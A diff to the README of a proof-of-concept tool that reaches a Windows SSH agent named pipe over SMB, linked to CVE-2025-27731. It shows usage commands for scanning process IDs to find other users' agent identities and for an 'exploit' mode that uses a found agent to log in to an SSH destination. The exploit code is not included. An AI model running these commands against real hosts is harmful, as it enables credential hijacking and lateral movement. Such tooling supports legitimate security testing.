@@ -11,7 +11,7 @@ An unrelated patch for CVE-2025-27731 addresses this issue by introducing `PIPE_
 
 The tool has two modes:
 
-- `analyze` authenticates to SMB, checks for the agent named pipe, and scans PIDs for accessible agent identities.
+- `analyze` authenticates to SMB and opens the agent named pipe using PID 4. Add `--find-users` to scan for accessible agent identities.
 - `exploit` opens one known PID and uses the accessible agent to authenticate to an SSH destination.
 
 Credentials are positional and must appear before the flags. Quote the entire `DOMAIN\user:password` value.
@@ -30,11 +30,22 @@ Check multiple hosts:
   --hosts hosts.txt
 ```
 
-The default scan is `4-10000`, in steps of four, using one authenticated SMB session per host. Change it with `--scan-pids`:
+The default check opens the pipe once with PID 4. A successful open reports the host as potentially vulnerable because its agent pipe accepts remote SMB clients; it does not establish that another user's keys are available.
+
+Add `--find-users` to search `4-10000` in steps of four, reusing the same authenticated SMB session:
 
 ```sh
 ./ssh-poc analyze 'EXAMPLE\user:password' \
   --host WIN01.EXAMPLE.TEST \
+  --find-users
+```
+
+Change the range with `--scan-pids`, which requires `--find-users`:
+
+```sh
+./ssh-poc analyze 'EXAMPLE\user:password' \
+  --host WIN01.EXAMPLE.TEST \
+  --find-users \
   --scan-pids 4-65535 \
   --timeout 30m
 ```
@@ -43,7 +54,7 @@ Results include the accessible username, PID, and a ready-to-run exploit command
 
 ## Exploitation
 
-Use a PID returned by `analyze`:
+Use a PID returned by `analyze --find-users`:
 
 ```sh
 ./ssh-poc exploit 'EXAMPLE\user:password' \
@@ -132,9 +143,11 @@ Install Go 1.24 or newer, then run these commands from the repository root:
 
 ```sh
 go version
+cd src
 go test -mod=vendor ./...
 go vet -mod=vendor ./...
-CGO_ENABLED=0 go build -mod=vendor -trimpath -o ssh-poc .
+CGO_ENABLED=0 go build -mod=vendor -trimpath -o ../ssh-poc .
+cd ..
 ./ssh-poc --help
 ```
 
